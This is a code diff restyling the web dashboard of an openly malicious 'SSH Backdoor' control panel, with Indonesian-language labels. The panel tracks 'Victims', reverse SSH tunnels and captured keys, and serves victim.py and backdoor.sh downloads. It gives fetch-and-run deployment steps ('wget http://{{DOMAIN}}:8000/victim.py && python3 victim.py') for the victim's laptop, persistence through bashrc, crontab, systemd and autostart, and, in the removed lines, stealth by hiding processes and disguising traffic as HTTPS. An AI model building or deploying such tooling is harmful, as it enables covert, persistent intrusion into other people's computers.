@@ -332,148 +332,819 @@ async def api_stats():
     return {"stats": stats}
 
 # ============ DASHBOARD HTML ============
-HTML_TEMPLATE = """<html>
+HTML_TEMPLATE = """<!DOCTYPE html>
+<html lang="en">
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <title>SSH Backdoor — {{DOMAIN}}</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
 <style>
-* {{ margin: 0; padding: 0; box-sizing: border-box; }}
-body {{ font-family: 'Courier New', monospace; background: #0a0a0a; color: #0f0; min-height: 100vh; }}
-.wrap {{ max-width: 900px; margin: 0 auto; padding: 20px; }}
-h1 {{ text-align: center; padding: 25px 0; border-bottom: 2px solid #0f0; margin-bottom: 25px; font-size: 22px; letter-spacing: 2px; }}
-.card {{ background: #111; border: 1px solid #0f0; border-radius: 8px; padding: 20px; margin-bottom: 20px; }}
-h2 {{ margin-bottom: 12px; color: #0f0; font-size: 15px; }}
-.label {{ display: block; margin-bottom: 5px; color: #0f0; font-size: 12px; }}
-input, textarea {{ background: #1a1a1a; border: 1px solid #0f0; color: #0f0; padding: 10px; border-radius: 6px; font-family: monospace; width: 100%; margin-bottom: 12px; font-size: 13px; }}
-input::placeholder, textarea::placeholder {{ color: #444; }}
-.btn {{ display: inline-block; background: #0f0; color: #000; padding: 10px 20px; border: none; border-radius: 6px; cursor: pointer; font-weight: bold; font-size: 13px; margin-right: 8px; margin-bottom: 8px; font-family: monospace; text-decoration: none; }}
-.btn:hover {{ background: #0c0; }}
-.btn-sm {{ padding: 6px 12px; font-size: 11px; }}
-pre {{ background: #1a1a1a; padding: 15px; border-radius: 6px; overflow-x: auto; margin: 8px 0; font-size: 12px; color: #0f0; line-height: 1.6; }}
-.step {{ display: flex; align-items: flex-start; gap: 10px; margin-bottom: 10px; }}
-.step-num {{ background: #0f0; color: #000; width: 22px; height: 22px; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-weight: bold; font-size: 11px; flex-shrink: 0; }}
-.status {{ display: inline-block; padding: 2px 8px; border-radius: 4px; font-size: 11px; font-weight: bold; }}
-.status.online {{ background: #0f0; color: #000; }}
-.status.offline {{ background: #f00; color: #fff; }}
-.tunnel-item {{ background: #1a1a1a; padding: 10px 15px; border-radius: 6px; margin-bottom: 8px; display: flex; justify-content: space-between; align-items: center; }}
-.tunnel-item:hover {{ background: #222; }}
-.log {{ background: #050505; border: 1px solid #333; padding: 10px; border-radius: 4px; max-height: 200px; overflow-y: auto; font-size: 11px; }}
-.log-entry {{ padding: 2px 0; border-bottom: 1px solid #111; color: #888; }}
-.toast {{ position: fixed; bottom: 20px; right: 20px; background: #0f0; color: #000; padding: 12px 20px; border-radius: 6px; font-weight: bold; font-size: 13px; transform: translateY(100px); opacity: 0; transition: all 0.3s; z-index: 999; }}
-.toast.show {{ transform: translateY(0); opacity: 1; }}
-.info-box {{ background: #1a1a1a; padding: 12px; border-radius: 6px; margin: 10px 0; font-size: 12px; line-height: 1.6; }}
-.stats-grid {{ display: grid; grid-template-columns: repeat(4, 1fr); gap: 15px; margin-bottom: 20px; }}
-.stat-card {{ background: #111; border: 1px solid #0f0; border-radius: 8px; padding: 15px; text-align: center; }}
-.stat-number {{ font-size: 28px; font-weight: bold; color: #0f0; }}
-.stat-label {{ font-size: 11px; color: #888; margin-top: 5px; }}
-a {{ color: #0f0; text-decoration: none; }}
+:root {
+  --bg-primary: #09090b;
+  --bg-secondary: #18181b;
+  --bg-card: #1c1c20;
+  --bg-card-hover: #232328;
+  --border: #27272a;
+  --border-hover: #3f3f46;
+  --text-primary: #fafafa;
+  --text-secondary: #a1a1aa;
+  --text-muted: #71717a;
+  --accent: #3b82f6;
+  --accent-hover: #2563eb;
+  --accent-glow: rgba(59, 130, 246, 0.15);
+  --success: #10b981;
+  --success-bg: rgba(16, 185, 129, 0.1);
+  --danger: #ef4444;
+  --danger-bg: rgba(239, 68, 68, 0.1);
+  --warning: #f59e0b;
+  --warning-bg: rgba(245, 158, 11, 0.1);
+  --radius: 12px;
+  --radius-sm: 8px;
+}
+
+* { margin: 0; padding: 0; box-sizing: border-box; }
+
+body {
+  font-family: 'Inter', -apple-system, sans-serif;
+  background: var(--bg-primary);
+  color: var(--text-primary);
+  min-height: 100vh;
+  -webkit-font-smoothing: antialiased;
+}
+
+/* Top Navigation */
+.nav {
+  position: sticky;
+  top: 0;
+  z-index: 100;
+  background: rgba(9, 9, 11, 0.8);
+  backdrop-filter: blur(12px);
+  border-bottom: 1px solid var(--border);
+  padding: 0 24px;
+  height: 64px;
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+}
+
+.nav-brand {
+  display: flex;
+  align-items: center;
+  gap: 12px;
+}
+
+.nav-logo {
+  width: 36px;
+  height: 36px;
+  background: linear-gradient(135deg, var(--accent), #8b5cf6);
+  border-radius: var(--radius-sm);
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  font-size: 18px;
+  font-weight: 700;
+  color: white;
+}
+
+.nav-title {
+  font-size: 16px;
+  font-weight: 700;
+  letter-spacing: -0.02em;
+}
+
+.nav-subtitle {
+  font-size: 11px;
+  color: var(--text-muted);
+  font-weight: 500;
+}
+
+.nav-status {
+  display: flex;
+  align-items: center;
+  gap: 8px;
+  padding: 6px 12px;
+  background: var(--success-bg);
+  border: 1px solid rgba(16, 185, 129, 0.2);
+  border-radius: 20px;
+  font-size: 12px;
+  font-weight: 600;
+  color: var(--success);
+}
+
+.nav-status .dot {
+  width: 6px;
+  height: 6px;
+  background: var(--success);
+  border-radius: 50%;
+  animation: pulse 2s infinite;
+}
+
+@keyframes pulse {
+  0%, 100% { opacity: 1; }
+  50% { opacity: 0.4; }
+}
+
+/* Main Layout */
+.main {
+  max-width: 1200px;
+  margin: 0 auto;
+  padding: 32px 24px;
+}
+
+/* Stats Grid */
+.stats-grid {
+  display: grid;
+  grid-template-columns: repeat(4, 1fr);
+  gap: 16px;
+  margin-bottom: 32px;
+}
+
+.stat-card {
+  background: var(--bg-card);
+  border: 1px solid var(--border);
+  border-radius: var(--radius);
+  padding: 20px;
+  transition: all 0.2s;
+  position: relative;
+  overflow: hidden;
+}
+
+.stat-card::before {
+  content: '';
+  position: absolute;
+  top: 0;
+  left: 0;
+  right: 0;
+  height: 2px;
+  background: linear-gradient(90deg, var(--accent), #8b5cf6);
+  opacity: 0;
+  transition: opacity 0.2s;
+}
+
+.stat-card:hover {
+  border-color: var(--border-hover);
+  transform: translateY(-2px);
+}
+
+.stat-card:hover::before {
+  opacity: 1;
+}
+
+.stat-icon {
+  width: 40px;
+  height: 40px;
+  border-radius: var(--radius-sm);
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  font-size: 18px;
+  margin-bottom: 12px;
+}
+
+.stat-icon.blue { background: var(--accent-glow); color: var(--accent); }
+.stat-icon.green { background: var(--success-bg); color: var(--success); }
+.stat-icon.purple { background: rgba(139, 92, 246, 0.1); color: #8b5cf6; }
+.stat-icon.orange { background: var(--warning-bg); color: var(--warning); }
+
+.stat-value {
+  font-size: 28px;
+  font-weight: 700;
+  letter-spacing: -0.02em;
+  margin-bottom: 4px;
+}
+
+.stat-label {
+  font-size: 12px;
+  color: var(--text-muted);
+  font-weight: 500;
+  text-transform: uppercase;
+  letter-spacing: 0.05em;
+}
+
+/* Section */
+.section {
+  margin-bottom: 32px;
+}
+
+.section-header {
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+  margin-bottom: 16px;
+}
+
+.section-title {
+  font-size: 14px;
+  font-weight: 600;
+  letter-spacing: -0.01em;
+  color: var(--text-primary);
+}
+
+.section-badge {
+  font-size: 11px;
+  padding: 4px 10px;
+  background: var(--bg-secondary);
+  border: 1px solid var(--border);
+  border-radius: 12px;
+  color: var(--text-muted);
+  font-weight: 500;
+}
+
+/* Cards */
+.card {
+  background: var(--bg-card);
+  border: 1px solid var(--border);
+  border-radius: var(--radius);
+  overflow: hidden;
+}
+
+.card-header {
+  padding: 16px 20px;
+  border-bottom: 1px solid var(--border);
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+}
+
+.card-title {
+  font-size: 13px;
+  font-weight: 600;
+}
+
+.card-body {
+  padding: 20px;
+}
+
+/* Tunnel List */
+.tunnel-list {
+  display: flex;
+  flex-direction: column;
+  gap: 8px;
+}
+
+.tunnel-item {
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+  padding: 12px 16px;
+  background: var(--bg-secondary);
+  border: 1px solid var(--border);
+  border-radius: var(--radius-sm);
+  transition: all 0.15s;
+}
+
+.tunnel-item:hover {
+  background: var(--bg-card-hover);
+  border-color: var(--border-hover);
+}
+
+.tunnel-info {
+  display: flex;
+  align-items: center;
+  gap: 12px;
+}
+
+.tunnel-avatar {
+  width: 32px;
+  height: 32px;
+  border-radius: var(--radius-sm);
+  background: var(--accent-glow);
+  color: var(--accent);
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  font-size: 14px;
+  font-weight: 600;
+}
+
+.tunnel-name {
+  font-size: 13px;
+  font-weight: 600;
+  font-family: 'JetBrains Mono', monospace;
+}
+
+.tunnel-meta {
+  font-size: 11px;
+  color: var(--text-muted);
+  margin-top: 2px;
+}
+
+.tunnel-status {
+  display: flex;
+  align-items: center;
+  gap: 6px;
+  font-size: 11px;
+  font-weight: 600;
+  padding: 4px 10px;
+  border-radius: 12px;
+}
+
+.tunnel-status.online {
+  background: var(--success-bg);
+  color: var(--success);
+}
+
+.tunnel-status.online::before {
+  content: '';
+  width: 6px;
+  height: 6px;
+  background: var(--success);
+  border-radius: 50%;
+}
+
+.tunnel-status.offline {
+  background: var(--danger-bg);
+  color: var(--danger);
+}
+
+.tunnel-status.offline::before {
+  content: '';
+  width: 6px;
+  height: 6px;
+  background: var(--danger);
+  border-radius: 50%;
+}
+
+/* Empty State */
+.empty-state {
+  text-align: center;
+  padding: 40px 20px;
+  color: var(--text-muted);
+}
+
+.empty-icon {
+  font-size: 32px;
+  margin-bottom: 12px;
+  opacity: 0.5;
+}
+
+.empty-text {
+  font-size: 13px;
+  font-weight: 500;
+}
+
+/* Buttons */
+.btn {
+  display: inline-flex;
+  align-items: center;
+  gap: 6px;
+  padding: 8px 16px;
+  border-radius: var(--radius-sm);
+  font-size: 13px;
+  font-weight: 500;
+  font-family: inherit;
+  border: 1px solid var(--border);
+  background: var(--bg-secondary);
+  color: var(--text-primary);
+  cursor: pointer;
+  transition: all 0.15s;
+  text-decoration: none;
+}
+
+.btn:hover {
+  background: var(--bg-card-hover);
+  border-color: var(--border-hover);
+}
+
+.btn-primary {
+  background: var(--accent);
+  border-color: var(--accent);
+  color: white;
+}
+
+.btn-primary:hover {
+  background: var(--accent-hover);
+  border-color: var(--accent-hover);
+}
+
+.btn-sm {
+  padding: 6px 12px;
+  font-size: 12px;
+}
+
+.btn-group {
+  display: flex;
+  gap: 8px;
+  flex-wrap: wrap;
+}
+
+/* Code Block */
+.code-block {
+  background: var(--bg-secondary);
+  border: 1px solid var(--border);
+  border-radius: var(--radius-sm);
+  padding: 16px;
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 12px;
+  color: var(--text-primary);
+  overflow-x: auto;
+  line-height: 1.6;
+  margin-bottom: 8px;
+}
+
+.code-block .comment {
+  color: var(--text-muted);
+}
+
+.code-block .cmd {
+  color: var(--accent);
+}
+
+/* Steps */
+.steps {
+  display: flex;
+  flex-direction: column;
+  gap: 12px;
+}
+
+.step {
+  display: flex;
+  align-items: flex-start;
+  gap: 12px;
+  padding: 12px;
+  border-radius: var(--radius-sm);
+  background: var(--bg-secondary);
+  border: 1px solid var(--border);
+}
+
+.step-num {
+  width: 24px;
+  height: 24px;
+  border-radius: 50%;
+  background: var(--accent);
+  color: white;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  font-size: 12px;
+  font-weight: 700;
+  flex-shrink: 0;
+}
+
+.step-content {
+  flex: 1;
+}
+
+.step-title {
+  font-size: 13px;
+  font-weight: 600;
+  margin-bottom: 4px;
+}
+
+.step-desc {
+  font-size: 12px;
+  color: var(--text-muted);
+}
+
+/* Two Column Layout */
+.two-col {
+  display: grid;
+  grid-template-columns: 1fr 1fr;
+  gap: 24px;
+}
+
+/* Info Grid */
+.info-grid {
+  display: grid;
+  grid-template-columns: repeat(2, 1fr);
+  gap: 12px;
+}
+
+.info-item {
+  padding: 12px;
+  background: var(--bg-secondary);
+  border: 1px solid var(--border);
+  border-radius: var(--radius-sm);
+}
+
+.info-label {
+  font-size: 11px;
+  color: var(--text-muted);
+  font-weight: 500;
+  margin-bottom: 4px;
+}
+
+.info-value {
+  font-size: 13px;
+  font-weight: 500;
+  font-family: 'JetBrains Mono', monospace;
+  color: var(--text-primary);
+}
+
+/* Logs */
+.log-list {
+  max-height: 300px;
+  overflow-y: auto;
+  display: flex;
+  flex-direction: column;
+  gap: 2px;
+}
+
+.log-entry {
+  display: flex;
+  align-items: flex-start;
+  gap: 8px;
+  padding: 8px 12px;
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 11px;
+  color: var(--text-secondary);
+  border-bottom: 1px solid var(--border);
+}
+
+.log-entry:last-child {
+  border-bottom: none;
+}
+
+.log-time {
+  color: var(--text-muted);
+  white-space: nowrap;
+}
+
+.log-level {
+  font-weight: 600;
+  padding: 1px 6px;
+  border-radius: 4px;
+  font-size: 10px;
+}
+
+.log-level.INFO {
+  background: var(--accent-glow);
+  color: var(--accent);
+}
+
+.log-message {
+  flex: 1;
+  color: var(--text-primary);
+}
+
+/* Loading Animation */
+.loading {
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  gap: 6px;
+  padding: 20px;
+  color: var(--text-muted);
+  font-size: 12px;
+}
+
+.loading-dot {
+  width: 6px;
+  height: 6px;
+  background: var(--text-muted);
+  border-radius: 50%;
+  animation: loading 1.4s infinite ease-in-out both;
+}
+
+.loading-dot:nth-child(1) { animation-delay: -0.32s; }
+.loading-dot:nth-child(2) { animation-delay: -0.16s; }
+
+@keyframes loading {
+  0%, 80%, 100% { transform: scale(0); }
+  40% { transform: scale(1); }
+}
+
+/* Responsive */
+@media (max-width: 768px) {
+  .stats-grid {
+    grid-template-columns: repeat(2, 1fr);
+  }
+  .two-col {
+    grid-template-columns: 1fr;
+  }
+  .nav {
+    padding: 0 16px;
+  }
+  .main {
+    padding: 24px 16px;
+  }
+  .info-grid {
+    grid-template-columns: 1fr;
+  }
+}
 </style>
 </head>
 <body>
-<div class="wrap">
-<h1>SSH BACKDOOR — {{DOMAIN}}</h1>
 
-<!-- STATS -->
-<div class="stats-grid" id="stats-grid">
-<div class="stat-card"><div class="stat-number" id="stat-victims">0</div><div class="stat-label">Victims</div></div>
-<div class="stat-card"><div class="stat-number" id="stat-tunnels">0</div><div class="stat-label">Active Tunnels</div></div>
-<div class="stat-card"><div class="stat-number" id="stat-keys">0</div><div class="stat-label">SSH Keys</div></div>
-<div class="stat-card"><div class="stat-number" id="stat-logs">0</div><div class="stat-label">Total Logs</div></div>
-</div>
+<!-- Navigation -->
+<nav class="nav">
+  <div class="nav-brand">
+    <div class="nav-logo">S</div>
+    <div>
+      <div class="nav-title">SSH Backdoor</div>
+      <div class="nav-subtitle">{{DOMAIN}}</div>
+    </div>
+  </div>
+  <div class="nav-status">
+    <span class="dot"></span>
+    Online
+  </div>
+</nav>
 
-<!-- SERVER INFO -->
-<div class="card">
-<h2>Server Info</h2>
-<div class="info-box">
-<b>Domain:</b> {{DOMAIN}}<br>
-<b>SSH Key:</b> {{SSH_KEY_PATH}}<br>
-<b>Reverse Port:</b> {{{REVERSE_PORT}}}<br>
-<b>Connect:</b> <code>ssh -p {{{REVERSE_PORT}}} localhost</code><br>
-<b>Dashboard:</b> http://{{DOMAIN}}:8000
-</div>
-</div>
+<!-- Main Content -->
+<main class="main">
 
-<!-- DOWNLOAD VICTIM -->
-<div class="card">
-<h2>Download Victim Script</h2>
-<p style="font-size:12px; color:#888; margin-bottom:12px;">Kirim file ini ke laptop korban:</p>
-<a class="btn" href="/victim.py">Download victim.py</a>
-<a class="btn" href="/api/victim.py" target="_blank">Lihat Script</a>
-<a class="btn" href="/api/download-script">Download backdoor.sh</a>
-</div>
-
-<!-- VICTIM COMMANDS -->
-<div class="card">
-<h2>Command di Laptop Korban</h2>
-<p style="font-size:12px; color:#888; margin-bottom:12px;">Korban cukup jalankan command ini:</p>
-
-<div class="step"><div class="step-num">1</div><div><b>Download:</b><br><code>wget http://{{DOMAIN}}:8000/victim.py</code></div></div>
-<div class="step"><div class="step-num">2</div><div><b>Jalankan (auto-install semua tempat):</b><br><code>python3 victim.py</code></div></div>
-<div class="step"><div class="step-num">3</div><div><b>Cek status:</b><br><code>python3 victim.py --status</code></div></div>
-<div class="step"><div class="step-num">4</div><div><b>Hapus backdoor:</b><br><code>python3 victim.py --stop</code></div></div>
-</div>
-
-<!-- STEALTH MODE -->
-<div class="card">
-<h2>Stealth Mode (Invisible)</h2>
-<div class="info-box">
-<b>Port {{{REVERSE_PORT}}}** = HTTPS port (nyamar sebagai traffic SSL)<br>
-<b>Systemd service** = auto-restart setiap mati<br>
-<b>Crontab @reboot** = auto-start setiap reboot<br>
-<b>SSH key** = login tanpa password<br>
-<b>Hidden process** = double-fork daemon (invisible di ps)<br>
-<b>Login scripts** = .bashrc, .xinitrc, autostart, dll
-</div>
+<!-- Stats -->
+<div class="stats-grid">
+  <div class="stat-card">
+    <div class="stat-icon blue">👥</div>
+    <div class="stat-value" id="stat-victims">0</div>
+    <div class="stat-label">Victims</div>
+  </div>
+  <div class="stat-card">
+    <div class="stat-icon green">🔗</div>
+    <div class="stat-value" id="stat-tunnels">0</div>
+    <div class="stat-label">Active Tunnels</div>
+  </div>
+  <div class="stat-card">
+    <div class="stat-icon purple">🔑</div>
+    <div class="stat-value" id="stat-keys">0</div>
+    <div class="stat-label">SSH Keys</div>
+  </div>
+  <div class="stat-card">
+    <div class="stat-icon orange">📋</div>
+    <div class="stat-value" id="stat-logs">0</div>
+    <div class="stat-label">Total Logs</div>
+  </div>
 </div>
 
-<!-- CONNECT -->
-<div class="card">
-<h2>Connect dari Server Lo</h2>
-<p style="font-size:12px; color:#888; margin-bottom:12px;">Setelah korban connect, jalankan ini di server lo:</p>
-<pre>ssh -p {{{REVERSE_PORT}}} localhost
-# atau
-ssh -p {{{REVERSE_PORT}}} root@localhost</pre>
+<!-- Quick Actions -->
+<div class="section">
+  <div class="section-header">
+    <div class="section-title">Quick Actions</div>
+  </div>
+  <div class="btn-group">
+    <a href="/victim.py" class="btn btn-primary">⬇ Download victim.py</a>
+    <a href="/api/download-script" class="btn">📜 Download backdoor.sh</a>
+    <a href="/api/pubkey" class="btn" target="_blank">🔑 Get Public Key</a>
+  </div>
 </div>
 
-<!-- MONITOR -->
-<div class="card">
-<h2>Monitor Active Tunnels</h2>
-<div id="tunnel-list">
-<p style="font-size:12px; color:#888;">Checking...</p>
-</div>
-<button class="btn btn-sm" onclick="refreshTunnels()">Refresh</button>
+<!-- Deployment Steps -->
+<div class="section">
+  <div class="section-header">
+    <div class="section-title">Victim Deployment</div>
+  </div>
+  <div class="steps">
+    <div class="step">
+      <div class="step-num">1</div>
+      <div class="step-content">
+        <div class="step-title">Download victim.py</div>
+        <div class="step-desc">Kirim file ini ke laptop korban</div>
+      </div>
+    </div>
+    <div class="step">
+      <div class="step-num">2</div>
+      <div class="step-content">
+        <div class="step-title">Jalankan di mesin korban</div>
+        <div class="code-block">
+<span class="cmd">wget http://{{DOMAIN}}:8000/victim.py && python3 victim.py</span>
+        </div>
+      </div>
+    </div>
+    <div class="step">
+      <div class="step-num">3</div>
+      <div class="step-content">
+        <div class="step-title">Korban auto-installed ke bashrc, crontab, systemd, autostart</div>
+      </div>
+    </div>
+    <div class="step">
+      <div class="step-num">4</div>
+      <div class="step-content">
+        <div class="step-title">SSH balik dari server lo</div>
+        <div class="code-block">
+<span class="cmd">ssh -p {{REVERSE_PORT}} localhost</span>
+        </div>
+      </div>
+    </div>
+  </div>
 </div>
 
-<!-- VICTIMS LIST -->
-<div class="card">
-<h2>Victims List</h2>
-<div id="victim-list">
-<p style="font-size:12px; color:#888;">Loading...</p>
-</div>
-<button class="btn btn-sm" onclick="refreshVictims()">Refresh</button>
+<!-- Server Info -->
+<div class="section">
+  <div class="section-header">
+    <div class="section-title">Server Configuration</div>
+  </div>
+  <div class="info-grid">
+    <div class="info-item">
+      <div class="info-label">Domain</div>
+      <div class="info-value">{{DOMAIN}}</div>
+    </div>
+    <div class="info-item">
+      <div class="info-label">Dashboard</div>
+      <div class="info-value">:8000</div>
+    </div>
+    <div class="info-item">
+      <div class="info-label">Reverse SSH Port</div>
+      <div class="info-value" style="color: var(--success)">{{REVERSE_PORT}} (stealth)</div>
+    </div>
+    <div class="info-item">
+      <div class="info-label">SSH Key Path</div>
+      <div class="info-value" style="font-size:11px">{{SSH_KEY_PATH}}</div>
+    </div>
+  </div>
 </div>
 
-<!-- LOGS -->
-<div class="card">
-<h2>Server Logs</h2>
-<div class="log" id="logs">
-<div class="log-entry">[SYSTEM] Dashboard initialized</div>
-</div>
-<button class="btn btn-sm" onclick="refreshLogs()">Refresh</button>
-<button class="btn btn-sm" onclick="clearLogs()">Clear</button>
-</div>
+<!-- Two Column: Tunnels + Logs -->
+<div class="two-col">
+  <!-- Active Tunnels -->
+  <div class="section" style="margin-bottom:0">
+    <div class="section-header">
+      <div class="section-title">Active Tunnels</div>
+      <div style="display:flex;gap:8px;align-items:center">
+        <span class="section-badge" id="tunnel-count">0</span>
+        <button class="btn btn-sm" onclick="refreshTunnels()">Refresh</button>
+      </div>
+    </div>
+    <div class="card">
+      <div class="card-body">
+        <div id="tunnel-list">
+          <div class="loading">
+            <div class="loading-dot"></div>
+            <div class="loading-dot"></div>
+            <div class="loading-dot"></div>
+          </div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- Server Logs -->
+  <div class="section" style="margin-bottom:0">
+    <div class="section-header">
+      <div class="section-title">Server Logs</div>
+      <div style="display:flex;gap:8px;align-items:center">
+        <span class="section-badge">Recent</span>
+        <button class="btn btn-sm" onclick="refreshLogs()">Refresh</button>
+        <button class="btn btn-sm" onclick="clearLogs()">Clear</button>
+      </div>
+    </div>
+    <div class="card">
+      <div class="card-body" style="padding:0">
+        <div class="log-list" id="logs">
+          <div class="log-entry">
+            <span class="log-time">--:--:--</span>
+            <span class="log-level INFO">INFO</span>
+            <span class="log-message">Dashboard initialized</span>
+          </div>
+        </div>
+      </div>
+    </div>
+  </div>
 </div>
 
-<div class="toast" id="toast"></div>
+<!-- Victims List -->
+<div class="section">
+  <div class="section-header">
+    <div class="section-title">Registered Victims</div>
+    <div style="display:flex;gap:8px;align-items:center">
+      <span class="section-badge" id="victim-count">0</span>
+      <button class="btn btn-sm" onclick="refreshVictims()">Refresh</button>
+    </div>
+  </div>
+  <div class="card">
+    <div class="card-body">
+      <div id="victim-list">
+        <div class="loading">
+          <div class="loading-dot"></div>
+          <div class="loading-dot"></div>
+          <div class="loading-dot"></div>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+</main>
+
+<!-- Toast -->
+<div id="toast"></div>
 
 <script>
-function showToast(msg, color='#0f0') {
+function showToast(msg) {
     const toast = document.getElementById('toast');
     toast.textContent = msg;
-    toast.style.background = color;
-    toast.classList.add('show');
-    setTimeout(() => toast.classList.remove('show'), 3000);
+    toast.style.cssText = `
+        position:fixed;bottom:24px;right:24px;
+        background:#27272a;color:#fafafa;
+        padding:12px 20px;border-radius:10px;
+        font-size:13px;font-weight:500;
+        border:1px solid #3f3f46;
+        transform:translateY(100px);opacity:0;
+        transition:all 0.3s cubic-bezier(0.4,0,0.2,1);
+        z-index:999;font-family:Inter,sans-serif;
+    `;
+    requestAnimationFrame(() => {
+        toast.style.transform = 'translateY(0)';
+        toast.style.opacity = '1';
+        setTimeout(() => {
+            toast.style.transform = 'translateY(100px)';
+            toast.style.opacity = '0';
+        }, 3000);
+    });
 }
 
 async function loadStats() {
@@ -494,23 +1165,33 @@ async function refreshTunnels() {
         const res = await fetch('/api/status');
         const data = await res.json();
         const list = document.getElementById('tunnel-list');
-        if (data.tunnels.length === 0) {
-            list.innerHTML = '<p style="font-size:12px; color:#666;">Belum ada victim connect</p>';
+        const countEl = document.getElementById('tunnel-count');
+        if (countEl) countEl.textContent = data.tunnels?.length || 0;
+        
+        if (!data.tunnels || data.tunnels.length === 0) {
+            list.innerHTML = `<div class="empty-state">
+                <div class="empty-icon">🔌</div>
+                <div class="empty-text">Belum ada victim connect</div>
+            </div>`;
             return;
         }
-        list.innerHTML = data.tunnels.map(t => `
+        
+        list.innerHTML = '<div class="tunnel-list">' + data.tunnels.map(t => `
             <div class="tunnel-item">
-                <div>
-                    <b>${t.victim_ip}</b><br>
-                    <span style="font-size:11px; color:#888;">Port: ${t.port || 443} | Added: ${t.created_at ? new Date(t.created_at).toLocaleString() : 'N/A'}</span>
+                <div class="tunnel-info">
+                    <div class="tunnel-avatar">${(t.victim_ip||'?')[0].toUpperCase()}</div>
+                    <div>
+                        <div class="tunnel-name">${t.victim_ip || 'Unknown'}</div>
+                        <div class="tunnel-meta">Port: ${t.port || t.reverse_port || 443}${t.connected_at ? ' • ' + new Date(t.connected_at).toLocaleString() : ''}</div>
+                    </div>
                 </div>
-                <span class="status ${t.online || t.status === 'connected' ? 'online' : 'offline'}">
-                    ${t.online || t.status === 'connected' ? 'CONNECTED' : 'DISCONNECTED'}
-                </span>
+                <div class="tunnel-status ${t.online || t.status === 'connected' ? 'online' : 'offline'}">
+                    ${t.online || t.status === 'connected' ? 'Connected' : 'Disconnected'}
+                </div>
             </div>
-        `).join('');
+        `).join('') + '</div>';
     } catch(e) {
-        document.getElementById('tunnel-list').innerHTML = '<p style="font-size:12px; color:#f00;">Error loading</p>';
+        document.getElementById('tunnel-list').innerHTML = '<div class="empty-state"><div class="empty-text">Error loading</div></div>';
     }
 }
 
@@ -519,23 +1200,33 @@ async function refreshVictims() {
         const res = await fetch('/api/victims');
         const data = await res.json();
         const list = document.getElementById('victim-list');
-        if (data.victims.length === 0) {
-            list.innerHTML = '<p style="font-size:12px; color:#666;">Belum ada victims registered</p>';
+        const countEl = document.getElementById('victim-count');
+        if (countEl) countEl.textContent = data.victims?.length || 0;
+        
+        if (!data.victims || data.victims.length === 0) {
+            list.innerHTML = `<div class="empty-state">
+                <div class="empty-icon">🎯</div>
+                <div class="empty-text">Belum ada victims registered</div>
+            </div>`;
             return;
         }
-        list.innerHTML = data.victims.map(v => `
+        
+        list.innerHTML = '<div class="tunnel-list">' + data.victims.map(v => `
             <div class="tunnel-item">
-                <div>
-                    <b>${v.victim_ip}</b><br>
-                    <span style="font-size:11px; color:#888;">Host: ${v.hostname || 'Unknown'} | ${v.os || 'Unknown'} | ${v.platform || 'Unknown'}</span>
+                <div class="tunnel-info">
+                    <div class="tunnel-avatar">${(v.victim_ip||'?')[0].toUpperCase()}</div>
+                    <div>
+                        <div class="tunnel-name">${v.victim_ip || 'Unknown'}</div>
+                        <div class="tunnel-meta">${v.hostname || 'Unknown'} • ${v.os || 'Unknown'} • ${v.platform || 'Unknown'}</div>
+                    </div>
                 </div>
-                <span class="status ${v.status === 'active' ? 'online' : 'offline'}">
-                    ${v.status === 'active' ? 'ACTIVE' : 'INACTIVE'}
-                </span>
+                <div class="tunnel-status ${v.status === 'active' ? 'online' : 'offline'}">
+                    ${v.status === 'active' ? 'Active' : 'Inactive'}
+                </div>
             </div>
-        `).join('');
+        `).join('') + '</div>';
     } catch(e) {
-        document.getElementById('victim-list').innerHTML = '<p style="font-size:12px; color:#f00;">Error loading</p>';
+        document.getElementById('victim-list').innerHTML = '<div class="empty-state"><div class="empty-text">Error loading</div></div>';
     }
 }
 
@@ -544,27 +1235,22 @@ async function refreshLogs() {
         const res = await fetch('/api/logs?n=100');
         const data = await res.json();
         const logEl = document.getElementById('logs');
-        if (data.logs.length === 0) {
-            logEl.innerHTML = '<div class="log-entry">[SYSTEM] No logs yet</div>';
+        if (!data.logs || data.logs.length === 0) {
+            logEl.innerHTML = '<div class="empty-state"><div class="empty-text">No logs yet</div></div>';
             return;
         }
-        logEl.innerHTML = data.logs.map(l => `<div class="log-entry">[${l.level || 'INFO'}] ${l.message}</div>`).join('');
-    } catch(e) {
-        addLog('Error loading logs');
-    }
+        logEl.innerHTML = data.logs.map(l => `
+            <div class="log-entry">
+                <span class="log-time">${l.created_at ? new Date(l.created_at).toLocaleTimeString() : '--:--:--'}</span>
+                <span class="log-level ${l.level || 'INFO'}">${l.level || 'INFO'}</span>
+                <span class="log-message">${l.message}</span>
+            </div>
+        `).join('');
+    } catch(e) {}
 }
 
 function clearLogs() {
-    document.getElementById('logs').innerHTML = '<div class="log-entry">[SYSTEM] Logs cleared</div>';
-}
-
-function addLog(msg) {
-    const logs = document.getElementById('logs');
-    const time = new Date().toLocaleTimeString();
-    const div = document.createElement('div');
-    div.className = 'log-entry';
-    div.textContent = `[${time}] ${msg}`;
-    logs.prepend(div);
+    document.getElementById('logs').innerHTML = '<div class="empty-state"><div class="empty-text">Logs cleared</div></div>';
 }
 
 // Init
@@ -575,6 +1261,7 @@ refreshLogs();
 setInterval(loadStats, 30000);
 setInterval(refreshTunnels, 15000);
 setInterval(refreshVictims, 30000);
+setInterval(refreshLogs, 30000);
 </script>
 </body>
 </html>"""
